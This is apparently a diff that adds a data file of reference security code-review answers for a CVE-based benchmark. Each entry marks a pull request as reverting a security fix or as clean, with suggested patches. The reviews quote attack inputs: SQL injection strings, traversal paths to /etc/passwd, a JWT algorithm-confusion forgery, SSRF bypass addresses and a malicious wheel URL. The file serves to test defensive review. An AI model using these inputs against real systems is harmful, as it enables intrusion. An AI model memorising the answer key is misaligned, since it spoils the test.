+    "improved_code": "merged_options = cast(\"Options\", dict(options))\nif not merged_options.get(\"verify_signature\", True):\n    merged_options[\"verify_exp\"] = merged_options.get(\"verify_exp\", False)\n    merged_options[\"verify_nbf\"] = merged_options.get(\"verify_nbf\", False)\n    merged_options[\"verify_iat\"] = merged_options.get(\"verify_iat\", False)\n    merged_options[\"verify_aud\"] = merged_options.get(\"verify_aud\", False)\n    merged_options[\"verify_iss\"] = merged_options.get(\"verify_iss\", False)\n    merged_options[\"verify_sub\"] = merged_options.get(\"verify_sub\", False)\n    merged_options[\"verify_jti\"] = merged_options.get(\"verify_jti\", False)\nreturn {**self.options, **merged_options}\n"
+   }
+  ],
+  "security_concerns": "Validation bypass via input mutation: `_merge_options` modifies the caller's `options` dict in place. If an application reuses one dict, first with `verify_signature: False` and later with `verify_signature: True`, the earlier call leaves `verify_exp`, `verify_aud`, `verify_iss` and the other claim checks set to False. The later call then skips claim validation without any warning. This needs the caller to reuse the dict, so it is narrow, but it can quietly accept expired or wrong-audience tokens.\n"
+ },
+ "clean-cve-2026-114605-dnspython-pointer-chain": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "dns/name.py\n",
+    "issue_header": "Valid Messages Rejected\n",
+    "issue_content": "The hard cap of 16 pointer hops can reject valid compressed names. Compression pointers may legitimately chain: a name ends in a pointer to a suffix that itself ends in a pointer, and so on. This happens when successive owner names each add one label to the previous name, for example in a zone transfer of a deeply nested zone, where chain length can approach the 127-label name limit. Such messages parsed fine before this PR. They now raise `PointerChainTooLong` (a `FormError`) and the whole message fails to parse. The existing strictly-backward check already rules out loops, so the cap only needs to bound the work done. A limit tied to the maximum label count of a name (128) bounds the work without rejecting valid data.\n",
+    "start_line": 1143,
+    "end_line": 1143,
+    "existing_code": "MAX_COMPRESSION_POINTER_CHAIN = 16\n",
+    "improved_code": "MAX_COMPRESSION_POINTER_CHAIN = 128\n"
+   }
+  ],
+  "security_concerns": "No\n"
+ },
+ "revert-cve-2026-1207-django-raster-band": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "django/contrib/gis/db/backends/postgis/operations.py\n",
+    "issue_header": "SQL Injection\n",
+    "issue_content": "The integer check on `lookup.band_lhs` was removed, but the value is still interpolated directly into the SQL template with `\"%s, %s\" % (template_params[\"lhs\"], lookup.band_lhs)`. If the band index comes from user-controlled input (for example a raster lookup such as `rast__contains=(geom, band, ...)` built from request data), a string like `\"1) OR 1=1 --\"` is written into the query unescaped. This reopens a SQL injection hole on PostGIS raster lookups. Restore the `isinstance(..., int)` validation before the value is formatted into the SQL.\n",
+    "start_line": 53,
+    "end_line": 53,
+    "existing_code": "if lookup.band_lhs is not None and lhs_is_raster:\n",
+    "improved_code": "if lookup.band_lhs is not None and lhs_is_raster:\n    if not isinstance(lookup.band_lhs, int):\n        name = lookup.band_lhs.__class__.__name__\n        raise TypeError(f\"Band index must be an integer, but got {name!r}.\")\n"
+   },
+   {
+    "relevant_file": "django/contrib/gis/db/backends/postgis/operations.py\n",
+    "issue_header": "SQL Injection\n",
+    "issue_content": "The integer check on `lookup.band_rhs` was also removed, so the right-hand band index is formatted straight into the SQL string with no type validation. A non-integer value (for example a string containing SQL) supplied through a raster lookup's band index reaches the database as raw SQL. Restore the `isinstance(..., int)` check for the rhs band.\n",
+    "start_line": 64,
+    "end_line": 64,
+    "existing_code": "if lookup.band_rhs is not None and rhs_is_raster:\n",
+    "improved_code": "if lookup.band_rhs is not None and rhs_is_raster:\n    if not isinstance(lookup.band_rhs, int):\n        name = lookup.band_rhs.__class__.__name__\n        raise TypeError(f\"Band index must be an integer, but got {name!r}.\")\n"
+   }
+  ],
+  "security_concerns": "SQL injection: removing the `isinstance(lookup.band_lhs, int)` and `isinstance(lookup.band_rhs, int)` checks in `PostGISOperator` lets arbitrary non-integer band indices be interpolated unescaped into the generated SQL (`\"%s, %s\" % (template_params[\"lhs\"], lookup.band_lhs)`). Raster lookups that take a band index from untrusted input, such as a string like `\"1); SELECT pg_sleep(10) --\"`, can then inject SQL."
+ },
+ "revert-cve-2026-21447-bagisto-order-idor": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "packages/Webkul/Shop/src/Http/Controllers/Customer/Account/OrderController.php\n",
+    "issue_header": "Broken Access Control\n",
+    "issue_content": "The ownership check on the order was removed. `findOrFail($id)` now loads any order by ID, not only orders belonging to the logged-in customer (previously filtered by `customer_id` of the `customer` guard). Any authenticated customer can call the reorder action with another customer's order ID (IDs are sequential and easy to guess). The loop then adds that order's products and their `additional` data (selected options, custom/customizable option values) to the caller's cart. This exposes other customers' purchase details and lets someone reorder from orders that are not theirs. The previous 404 for non-owned orders is gone, and the change looks unrelated to the PR's stated purpose of updating the grid layout.\n",
+    "start_line": 65,
+    "end_line": 65,
+    "existing_code": "$order = $this->orderRepository->findOrFail($id);\n",
+    "improved_code": "$order = $this->orderRepository->findOneWhere([\n    'customer_id' => auth()->guard('customer')->id(),\n    'id'          => $id,\n]);\n\nabort_if(! $order, 404);\n"
+   }
+  ],
+  "security_concerns": "Insecure direct object reference (broken access control): `reorder()` in `OrderController` no longer restricts the order lookup to the authenticated customer's own orders. A logged-in customer can pass any order ID and have the items and their `additional` option data from another customer's order copied into their cart, which discloses other customers' order contents. Restore the `customer_id` constraint (or an equivalent policy check) and the 404 for orders that are not the caller's.\n"
+ },
+ "revert-cve-2025-62399-moodle-webservice-login": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "public/auth/webservice/auth.php\n",
+    "issue_header": "Authentication Bypass\n",
+    "issue_content": "The user lookup in `user_login_webservice` no longer filters on `auth => 'webservice'`, `deleted => '0'` and `suspended => '0'`. Any local account can now authenticate through the web service username/password path with its normal password. This includes accounts that use other auth plugins (for example `manual`, including admins) and suspended accounts. This bypasses both the suspension check and the restriction that only `webservice`-auth users may log in this way. Restore the removed conditions.\n",
+    "start_line": 76,
+    "end_line": 76,
+    "existing_code": "if ($user = $DB->get_record('user', array('username'=>$username, 'mnethostid'=>$CFG->mnet_localhost_id))) {\n",
+    "improved_code": "if ($user = $DB->get_record('user', [\n    'username' => $username,\n    'auth' => 'webservice',\n    'deleted' => '0',\n    'suspended' => '0',\n    'mnethostid' => $CFG->mnet_localhost_id,\n])) {\n"
+   }
+  ],
+  "security_concerns": "Authentication bypass: `user_login_webservice` in `public/auth/webservice/auth.php` drops the `auth`, `deleted` and `suspended` conditions from the user lookup. Suspended users, and users who belong to other auth plugins, can now pass web service password authentication and obtain access (including tokens or calls) that was previously blocked. For example, a suspended user with a valid password can authenticate via the web service login, and a `manual` account can use this path even though it is not a `webservice` account."
+ },
+ "revert-cve-2026-73556-vllm-regex-timeout": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "vllm/v1/structured_output/backend_lm_format_enforcer.py\n",
+    "issue_header": "Security Regression\n",
+    "issue_content": "Regex grammars are now built with a bare `lmformatenforcer.RegexParser(grammar_spec)` instead of `compile_regex_with_timeout`. A user-supplied pattern in `structured_outputs.regex` that compiles pathologically (e.g. nested quantifiers or very large alternations) can block the grammar-compile path with no time limit and stall other requests. The removed helper existed to bound exactly this. The `compile_regex_with_timeout` import removed at the top of the file must be restored with this change. The removal is also unrelated to the sparse-attention work described in the PR.\n",
+    "start_line": 110,
+    "end_line": 110,
+    "existing_code": "character_level_parser = lmformatenforcer.RegexParser(grammar_spec)\n",
+    "improved_code": "character_level_parser = compile_regex_with_timeout(\n    lmformatenforcer.RegexParser,\n    grammar_spec,\n)\n"
+   },
+   {
+    "relevant_file": "vllm/v1/structured_output/backend_lm_format_enforcer.py\n",
+    "issue_header": "Missing Validation\n",
+    "issue_content": "The regex branch of the request validator now returns without compiling the pattern. An invalid or uncompilable regex is no longer rejected up front with a `ValueError` (\"Failed to compile regex for lm-format-enforcer\"). The request is accepted and the failure only appears later, during backend grammar compilation, after the request is already in the engine. The timeout-guarded compile check should stay in the validator.\n",
+    "start_line": 155,
+    "end_line": 156,
+    "existing_code": "if so_params.regex:\n    return\n",
+    "improved_code": "if so_params.regex:\n    try:\n        compile_regex_with_timeout(lmformatenforcer.RegexParser, so_params.regex)\n    except Exception as err:\n        raise ValueError(\n            f\"Failed to compile regex for lm-format-enforcer: {err}\"\n        ) from err\n    return\n"
+   }
+  ],
+  "security_concerns": "Denial of service (ReDoS): the PR removes `compile_regex_with_timeout` from the lm-format-enforcer backend, both when building the grammar and in request validation. Regexes come from user requests (`structured_outputs.regex`). A crafted pattern that makes `lmformatenforcer.RegexParser` compile for a very long time is no longer cut off by a timeout, so one request can stall structured-output compilation for the whole server.\n"
+ },
+ "clean-cve-2025-56421-limesurvey-sortmethod": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "application/models/SurveysGroupsettings.php\n",
+    "issue_header": "Possible Regression\n",
+    "issue_content": "The `default` rule that set `othersettings` to `'{}'` for new `SurveysGroupsettings` records was removed in the same hunk that adds the validator, and nothing in the PR explains why. Unless the DB column has its own default, newly created group settings are now saved with NULL (or fail on a NOT NULL column). Code that reads the value with `json_decode($this->othersettings, true)` then gets null instead of an empty array. The new validator also now runs against that null value.\n",
+    "start_line": 106,
+    "end_line": 106,
+    "existing_code": "array('othersettings', 'LSYii_OtherSettingsValidator'),\n",
+    "improved_code": "array('othersettings', 'default', 'value' => '{}'),\narray('othersettings', 'LSYii_OtherSettingsValidator'),\n"
+   },
+   {
+    "relevant_file": "application/controllers/admin/Statistics.php\n",
+    "issue_header": "Incomplete Validation\n",
+    "issue_content": "The whitelist check uses the truthiness of `$sortmethod`, so the string `\"0\"` is falsy and skips validation. It is passed on unchanged to `_listcolumn`. A lone digit cannot inject SQL, so this is low severity. The request will still hit the query with an invalid sort direction and return a 500 instead of the intended 400. Compare against the empty string instead.\n",
+    "start_line": 521,
+    "end_line": 521,
+    "existing_code": "if ($sortmethod && !in_array($sortmethod, ['ASC', 'DESC'])) {\n",
+    "improved_code": "if ($sortmethod !== '' && !in_array($sortmethod, ['ASC', 'DESC'], true)) {\n"
+   },
+   {
+    "relevant_file": "application/core/LSYii_OtherSettingsValidator.php\n",
+    "issue_header": "Null Handling\n",
+    "issue_content": "`json_decode($object->$attribute, true)` receives null whenever `othersettings` is unset. `CValidator` does not skip empty values, so the validator runs on every `validate()` and `save()`. With the `'{}'` default removed from `SurveysGroupsettings`, null is now a likely input there. On PHP 8.1+ this raises a \"passing null to parameter\" deprecation, which can surface as an error depending on the error handler config. `Survey::setOtherSetting` already guards the same value with `?? ''`.\n",
+    "start_line": 27,
+    "end_line": 27,
+    "existing_code": "$otherSettings = json_decode($object->$attribute, true) ?: [];\n",
+    "improved_code": "$otherSettings = json_decode($object->$attribute ?? '', true) ?: [];\n"
+   }
+  ],
+  "security_concerns": "No"
+ },
+ "revert-cve-2026-31900-black-action-version-regex": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "action/main.py\n",
+    "issue_header": "Weakened Validation\n",
+    "issue_content": "The new `BLACK_VERSION_RE` accepts anything after `black` that starts with a character outside letters, digits, `.`, `_` and `-`. It no longer checks that the captured text is a list of PEP 440 version specifiers. Entries such as `black @ https://host/evil.whl` or `black; python_version > \"3\"` now match. The match is presumably used as the version specifier for the `pip install` of Black. That would let an untrusted `pyproject.toml` or `version` input install an arbitrary package from a URL instead of Black from the index. The impact is limited to setups where that input is not trusted, for example a fork PR run in a privileged workflow. Trailing whitespace is also now captured in the group, where the old pattern stripped it.\n",
+    "start_line": 20,
+    "end_line": 20,
+    "existing_code": "BLACK_VERSION_RE = re.compile(r\"^black([^A-Z0-9._-]+.*)$\", re.IGNORECASE)\n",
+    "improved_code": "BLACK_VERSION_RE = re.compile(\n    r\"^black((?:\\s*(?:~=|==|!=|<=|>=|<|>|===)\\s*[A-Za-z0-9*+._-]+)\"\n    r\"(?:\\s*,\\s*(?:~=|==|!=|<=|>=|<|>|===)\\s*[A-Za-z0-9*+._-]+)*)\\s*$\",\n    re.IGNORECASE,\n)\n"
+   },
+   {
+    "relevant_file": "scripts/check_pre_commit_rev_in_example.py\n",
+    "issue_header": "Possible Bug\n",
+    "issue_content": "When a `language-yaml` code block does not parse to a dict (for example an empty block, a list, or a scalar), the function returns. Every later YAML block in the file is then skipped without being checked, and the script exits 0. A non-matching block that appears before the pre-commit example makes the stale-`rev` check pass silently. The loop should move on to the next block instead of leaving the function.\n",
+    "start_line": 36,
+    "end_line": 37,
+    "existing_code": "if not isinstance(parsed, dict):\n    return\n",
+    "improved_code": "if not isinstance(parsed, dict):\n    continue\n"
+   },
+   {
+    "relevant_file": "scripts/check_pre_commit_rev_in_example.py\n",
+    "issue_header": "Possible Bug\n",
+    "issue_content": "`parsed[\"repos\"][0][\"rev\"]` makes two assumptions. The old code looped over every entry in `repos`, but this checks only the first one. A stale `rev` on a later repo, or a first repo that is not Black, is now checked wrongly or missed. Any dict-shaped YAML block without a `repos` key, such as a workflow or config snippet in the docs, raises `KeyError` and fails the hook with a traceback. The `isinstance(parsed, dict)` guard above suggests other YAML blocks are expected. This now runs on the Jupyter guide as well. Iterating over `parsed.get(\"repos\", [])` restores the previous per-repo behaviour and avoids the crash.\n",
+    "start_line": 38,
+    "end_line": 44,
+    "existing_code": "pre_commit_rev = parsed[\"repos\"][0][\"rev\"]\nif not pre_commit_rev == latest_tag:\n    print(\n        f\"Please set the rev in ``{filename}`` to be the latest one.\\n\"\n        f\"Expected {latest_tag}, got {pre_commit_rev}.\\n\"\n    )\n    sys.exit(1)\n",
+    "improved_code": "for repo in parsed.get(\"repos\", []):\n    pre_commit_rev = repo[\"rev\"]\n    if not pre_commit_rev == latest_tag:\n        print(\n            f\"Please set the rev in ``{filename}`` to be the latest one.\\n\"\n            f\"Expected {latest_tag}, got {pre_commit_rev}.\\n\"\n        )\n        sys.exit(1)\n"
+   },
+   {
+    "relevant_file": "scripts/check_pre_commit_rev_in_example.py\n",
+    "issue_header": "Silent Pass\n",
+    "issue_content": "The old code called `find(...)` and read `.string` on the result. If the YAML example was missing or renamed, it raised and the hook failed. `find_all` returns an empty list in that case, so the loop never runs and the script exits 0 without checking anything. This matters most for the newly added `using_black_with_jupyter_notebooks.md` check. If its example block is removed or changed to a different fence language, the rev check silently stops working. The impact is limited to a docs-consistency hook.\n",
+    "start_line": 32,
+    "end_line": 32,
+    "existing_code": "codeblocks = source_version_control_soup.find_all(class_=\"language-yaml\")\n",
+    "improved_code": "codeblocks = source_version_control_soup.find_all(class_=\"language-yaml\")\nif not codeblocks:\n    print(f\"No yaml code block found in ``{filename}``.\")\n    sys.exit(1)\n"
+   }
+  ],
+  "security_concerns": "Input validation weakened: the relaxed `BLACK_VERSION_RE` in `action/main.py` no longer restricts the captured text to version specifiers. If that text is appended to `black` and passed to `pip install`, a `pyproject.toml` entry or `version` input such as `black @ https://host/evil.whl` would install an arbitrary package from a URL on the runner. This is only exploitable where the project file or the input is attacker-controlled, for example fork PRs in privileged workflows."
+ },
+ "clean-cve-2026-28351-pypdf-runlength-limit": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [],
+  "security_concerns": "No"
+ },
+ "revert-cve-2026-112892-pillow-msp-runcount": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/PIL/MspImagePlugin.py\n",
+    "issue_header": "Missing Bounds Check\n",
+    "issue_content": "The per-row clamp to `self.state.xsize` was removed. Run lengths read from the file are now appended to `data` unbounded, so decoded output is no longer limited to the declared image size. A crafted MSP file with a small declared width/height and rows made of repeated `0, 255, x` run records expands about 85x per row (up to roughly 5 MB per row). That can exhaust memory without ever tripping the pixel-count decompression-bomb check. Any row whose runs exceed `xsize` also shifts every following row, so the image is silently corrupted. Restore the per-row limit for both run types.\n",
+    "start_line": 141,
+    "end_line": 150,
+    "existing_code": "idx = 0\nwhile idx < rowlen:\n    runtype = row[idx]\n    idx += 1\n    if runtype == 0:\n        runcount, runval = struct.unpack_from(\"Bc\", row, idx)\n        data += runval * runcount\n        idx += 2\n    else:\n        runcount = runtype\n",
+    "improved_code": "idx = 0\nrow_start = len(data)\nwhile idx < rowlen:\n    runtype = row[idx]\n    idx += 1\n    remaining = self.state.xsize - (len(data) - row_start)\n    if runtype == 0:\n        runcount, runval = struct.unpack_from(\"Bc\", row, idx)\n        data += runval * min(runcount, remaining)\n        idx += 2\n    else:\n        runcount = min(runtype, remaining)\n"
+   },
+   {
+    "relevant_file": ".github/workflows/wheels-dependencies.sh\n",
+    "issue_header": "Possible Bug\n",
+    "issue_content": "The `IS_MACOS` branch that built the first FreeType with `--with-harfbuzz=no` was removed, so every platform now uses `build_freetype` with FreeType's default HarfBuzz auto-detection. On iOS builds (`IOS_SDK` set) the HarfBuzz block is skipped, so there is no second pass, and this is the only FreeType that gets built. If `IS_MACOS` is also set on iOS builds, it can now pick up an unrelated HarfBuzz visible to pkg-config, such as a Homebrew install on the macOS runner. The result is a FreeType linked against a non-iOS, unbundled library. The same happens briefly on macOS before the rebuild. Keep an explicit `--with-harfbuzz=no` for the first FreeType build, at least on iOS.\n",
+    "start_line": 326,
+    "end_line": 326,
+    "existing_code": "build_freetype\n",
+    "improved_code": "if [[ -n \"$IOS_SDK\" ]]; then\n    build_simple freetype $FREETYPE_VERSION https://download.savannah.gnu.org/releases/freetype tar.gz --with-harfbuzz=no\nelse\n    build_freetype\nfi\n"
+   }
+  ],
+  "security_concerns": "Resource exhaustion: the MSP decoder no longer limits decoded row length to the image width. A small crafted MSP file can expand about 85x per row in memory, bypassing the dimension-based decompression-bomb check and causing a denial of service when an untrusted image is opened."
+ },
+ "revert-cve-2022-45199-pillow-tiff-samples": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/PIL/TiffImagePlugin.py\n",
+    "issue_header": "Removed DoS Guard\n",
+    "issue_content": "The PR deletes the `samples_per_pixel > MAX_SAMPLESPERPIXEL` check (and the `MAX_SAMPLESPERPIXEL` constant). That check was a denial-of-service guard. `SamplesPerPixel` is read from the file's tags and can be a LONG, and the removed comment says the tuple is extended to that length further down. A crafted TIFF with a single `BitsPerSample` value and `SamplesPerPixel` near 2**32 now makes `bps_tuple` get multiplied to billions of entries. The result is huge memory use or a `MemoryError` while merely opening the image, before any mode validation runs. This change is unrelated to the BMP RLE refactor and the description does not mention it. Restore both the constant and the check.\n",
+    "start_line": 1399,
+    "end_line": 1399,
+    "existing_code": "if samples_per_pixel < bps_actual_count:\n",
+    "improved_code": "if samples_per_pixel > MAX_SAMPLESPERPIXEL:\n    # DOS check, samples_per_pixel can be a Long, and we extend the tuple below\n    logger.error(\n        \"More samples per pixel than can be decoded: %s\", samples_per_pixel\n    )\n    raise SyntaxError(\"Invalid value for samples per pixel\")\n\nif samples_per_pixel < bps_actual_count:\n"
+   }
+  ],
+  "security_concerns": "Denial of service: removing the `MAX_SAMPLESPERPIXEL` check in `TiffImageFile._setup` lets an untrusted TIFF set `SamplesPerPixel` to a very large LONG value (up to about 4 billion). The code then extends the `bps_tuple` to that length. Merely opening such a file can exhaust memory and crash or hang the process. This is a regression of an existing mitigation for crafted image uploads."
+ },
+ "revert-cve-2016-5431-jose-php-hmac": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/JOSE/JWS.php\n",
+    "issue_header": "Algorithm Confusion\n",
+    "issue_content": "The guard that rejected HMAC algorithms when `$expected_alg` is not passed explicitly has been removed. When no algorithm is given, `alg` is now read from the attacker-controlled token header and `HS256`/`HS384`/`HS512` are accepted. If a caller verifies with an RSA public key (a PEM string, which is not secret) and does not pass `$expected_alg`, an attacker can set `alg: HS256`, compute an HMAC using the public key text as the secret, and the token verifies. This allows forging arbitrary signed tokens. The `# NOTE: might better to warn here` comment does not mitigate it. Restore the exception for auto-detected HMAC algorithms.\n",
+    "start_line": 124,
+    "end_line": 127,
+    "existing_code": "if (!$expected_alg) {\n    # NOTE: might better to warn here\n    $expected_alg = $this->header['alg'];\n}\n",
+    "improved_code": "if (!$expected_alg) {\n    $expected_alg = $this->header['alg'];\n    if (in_array($expected_alg, array('HS256', 'HS384', 'HS512'), true)) {\n        throw new JOSE_Exception_UnexpectedAlgorithm(\n            'HMAC algs MUST be explicitly specified as $expected_alg'\n        );\n    }\n}\n"
+   },
+   {
+    "relevant_file": "src/JOSE/JWS.php\n",
+    "issue_header": "Timing Attack\n",
+    "issue_content": "The HMAC signature is now compared with `===` instead of the constant-time `hash_equals`. A plain string comparison returns at the first differing byte. This makes the comparison timing-dependent and can let an attacker who can submit many tokens and measure response times recover a valid MAC byte by byte. The impact is limited to HS* verification, but the previous code was already constant-time, so this is a regression.\n",
+    "start_line": 132,
+    "end_line": 132,
+    "existing_code": "return $this->signature === hash_hmac($this->digest(), $signature_base_string, $public_key_or_secret, true);\n",
+    "improved_code": "return hash_equals($this->signature, hash_hmac($this->digest(), $signature_base_string, $public_key_or_secret, true));\n"
+   }
+  ],
+  "security_concerns": "JWT algorithm confusion / signature forgery: `JOSE_JWS::_verify` no longer refuses HMAC algorithms when `$expected_alg` is omitted. It trusts the `alg` header from the untrusted token. A caller that verifies with an RSA public key and relies on header auto-detection can be fed a token with `alg: HS256` that is HMAC-signed using the public key as the secret, and it will be accepted as valid. In addition, the HMAC comparison is no longer constant-time (`===` instead of `hash_equals`), which allows a timing side channel on signature verification.\n"
+ },
+ "revert-cve-2026-40086-rembg-model-path": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "rembg/sessions/ben_custom.py\n",
+    "issue_header": "Security Regression\n",
+    "issue_content": "The check that confined `model_path` to the models directory is removed, so `BenCustomSession` now accepts any path on the filesystem. When `model_path` comes from a request (for example the extras/session parameters of the HTTP server started by `s_command`), a caller can point the session at any file readable by the server process, for instance `/etc/...` or `../../..` paths. This lets them load arbitrary files as models and probe which paths exist from the resulting errors. The change is also unrelated to the `--no-ui` flag described in the PR and looks accidental. Restore the validation.\n",
+    "start_line": 78,
+    "end_line": 78,
+    "existing_code": "return os.path.abspath(os.path.expanduser(model_path))\n",
+    "improved_code": "abs_path = os.path.abspath(os.path.expanduser(model_path))\nallowed_dir = os.path.abspath(os.path.expanduser(cls.u2net_home()))\nif not abs_path.startswith(allowed_dir + os.sep) and abs_path != allowed_dir:\n    raise ValueError(\n        f\"model_path must be within the models directory: {allowed_dir}\"\n    )\nreturn abs_path\n"
+   },
+   {
+    "relevant_file": "rembg/sessions/dis_custom.py\n",
+    "issue_header": "Security Regression\n",
+    "issue_content": "The same directory restriction on `model_path` is removed from `DisCustomSession`. Any absolute path or `..` traversal is now accepted and passed on to model loading. If `model_path` is controllable by a remote client of the server, this allows loading arbitrary readable files as models and probing the server filesystem through error messages. Restore the validation.\n",
+    "start_line": 77,
+    "end_line": 77,
+    "existing_code": "return os.path.abspath(os.path.expanduser(model_path))\n",
+    "improved_code": "abs_path = os.path.abspath(os.path.expanduser(model_path))\nallowed_dir = os.path.abspath(os.path.expanduser(cls.u2net_home()))\nif not abs_path.startswith(allowed_dir + os.sep) and abs_path != allowed_dir:\n    raise ValueError(\n        f\"model_path must be within the models directory: {allowed_dir}\"\n    )\nreturn abs_path\n"
+   }
+  ],
+  "security_concerns": "Path traversal / arbitrary file access: `BenCustomSession` and `DisCustomSession` no longer verify that `model_path` stays inside the models directory (`u2net_home()`). If a remote client of the web server can supply `model_path` (for example through the extras/session parameters of the API), it can make the server open arbitrary files readable by the server process, such as `/etc/passwd` or `../../secret.onnx`. It can also probe the filesystem through the resulting error messages. The removed check should be reinstated."
+ },
+ "revert-cve-2025-15346-ssl-verify-fail-if-no-peer-cert": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "wolfssl/__init__.py\n",
+    "issue_header": "Weakened Verification\n",
+    "issue_content": "`CERT_REQUIRED` changed from `SSL_VERIFY_PEER | SSL_VERIFY_FAIL_IF_NO_PEER_CERT` (3) to plain `SSL_VERIFY_PEER` (1). The `FAIL_IF_NO_PEER_CERT` flag is dropped, so a server context with `verify_mode = CERT_REQUIRED` requests a client certificate but no longer rejects a client that sends none. Mutual-TLS deployments that rely on `CERT_REQUIRED` would silently accept unauthenticated clients. Code that sets the raw value 3 will now also raise `ValueError`, since 3 is not in `_VERIFY_MODE_LIST`.\n",
+    "start_line": 59,
+    "end_line": 59,
+    "existing_code": "CERT_REQUIRED = 1\n",
+    "improved_code": "CERT_REQUIRED = 3  # SSL_VERIFY_PEER | SSL_VERIFY_FAIL_IF_NO_PEER_CERT\n"
+   },
+   {
+    "relevant_file": "wolfssl/__init__.py\n",
+    "issue_header": "Removed Public API\n",
+    "issue_content": "The public constant `CERT_OPTIONAL` (mirrors `ssl.CERT_OPTIONAL`) is deleted and no longer in `_VERIFY_MODE_LIST`. Callers that use `wolfssl.CERT_OPTIONAL` or assign it to `verify_mode` get an `AttributeError`, or a `ValueError` if they pass the raw value. The \"verify the client cert only if one is presented\" mode no longer has a working constant. The diff gives no reason for removing it.\n",
+    "start_line": 61,
+    "end_line": 61,
+    "existing_code": "_VERIFY_MODE_LIST = [CERT_NONE, CERT_REQUIRED]\n",
+    "improved_code": "CERT_OPTIONAL = 1  # SSL_VERIFY_PEER\n_VERIFY_MODE_LIST = [CERT_NONE, CERT_OPTIONAL, CERT_REQUIRED]\n"
+   }
+  ],
+  "security_concerns": "Weakened certificate verification: `CERT_REQUIRED` no longer includes `SSL_VERIFY_FAIL_IF_NO_PEER_CERT`. A wolfSSL server configured for mutual TLS with `CERT_REQUIRED` will complete the handshake with a client that presents no certificate, so client authentication can be bypassed."
+ },
+ "revert-cve-2023-2356-mlflow-source-traversal": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "mlflow/server/handlers.py\n",
+    "issue_header": "Security Regression\n",
+    "issue_content": "The PR deletes `_validate_non_local_source_contains_relative_paths` and its only call in `_validate_source`. Model version sources with a non-local scheme (`http`, `https`, `mlflow-artifacts`, `s3`, etc.) or an absolute path are no longer checked for `..` segments. An authenticated user can call `_create_model_version` with a source such as `mlflow-artifacts://host:port/../../../../` or `http://host:port/api/2.0/mlflow-artifacts/artifacts/../../../../`. The server may then resolve that source against its own filesystem when model version artifacts are listed or downloaded. That is a path traversal that can read arbitrary files on the tracking server. The remaining checks in `_validate_source` only cover local and `file:` URIs, so they do not catch this. Unless there is an equivalent check elsewhere, restore the validation and its call at the end of `_validate_source`. Nothing in the PR description explains why the guard is safe to drop.\n",
+    "start_line": 1347,
+    "end_line": 1353
+   }
+  ],
+  "security_concerns": "Path traversal: removing `_validate_non_local_source_contains_relative_paths` and its call lets `_create_model_version` accept sources containing `../` segments for `http`, `https`, `mlflow-artifacts` and similar schemes. A user with permission to create model versions could use this to make the tracking server read files outside the intended artifact root, such as `mlflow-artifacts://host:port/../../../../etc/passwd`. That exposes arbitrary server files.\n"
+ },
+ "clean-cve-2025-11362-pdfmake-redirect-limit": {
+  "estimated_effort_to_review_[1-5]": 1,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [],
+  "security_concerns": "No\n"
+ },
+ "revert-cve-2026-53944-ghost-ipv6-ssrf": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "ghost/core/core/server/lib/request-external.js\n",
+    "issue_header": "SSRF Bypass\n",
+    "issue_content": "The post-normalization IPv4-mapped IPv6 re-check was deleted, so the IPv6 branch now ends in `return false` (treated as public) for any address that normalizes to `::ffff:a.b.c.d` or `::ffff:hhhh:hhhh`. The removed comment says these expanded forms (for example `0:0:0:0:0:ffff:127.0.0.1` or `0:0:0:0:0:ffff:a9fe:a9fe`) are only recognized after normalization. They are no longer mapped to their embedded IPv4 address, so loopback, private and cloud-metadata addresses (169.254.169.254) written this way pass `isPrivateIp` and re-open an SSRF hole in outbound requests. This removal is also unrelated to the discount changes in this PR. Restore the removed `v4DottedNorm` and `v4HexNorm` handling.\n",
+    "start_line": 142,
+    "end_line": 142
+   },
+   {
+    "relevant_file": "ghost/core/core/server/services/members/members-api/utils/get-discount-window.js\n",
+    "issue_header": "Off-by-one\n",
+    "issue_content": "`getLastDiscountedPayment` treats a billing date equal to `discountEnd` as discounted, but the caller's own check (`discountEnd <= currentPeriodEnd` returns null) treats a discount ending exactly at a billing date as not covering that payment. When `discount_end` falls exactly on a billing instant, which is typical for a coupon applied at subscription creation (start + N months), the returned `end` is one cycle too late. Example: a 3-month coupon started Jan 15 10:00Z gives a `discount_end` of Apr 15 10:00Z. With `current_period_end` at Mar 15 10:00Z, the function returns Apr 15 although Mar 15 is the last discounted payment. The legacy branch returns start + (n-1) months, so the two paths disagree on the same data. If Stripe's timestamps differ by a few seconds the result can be correct, so this depends on exact equality. Use `>=` for the comparison.\n",
+    "start_line": 34,
+    "end_line": 34,
+    "existing_code": "if (lastDiscountedBillingDate > discountEnd) {\n",
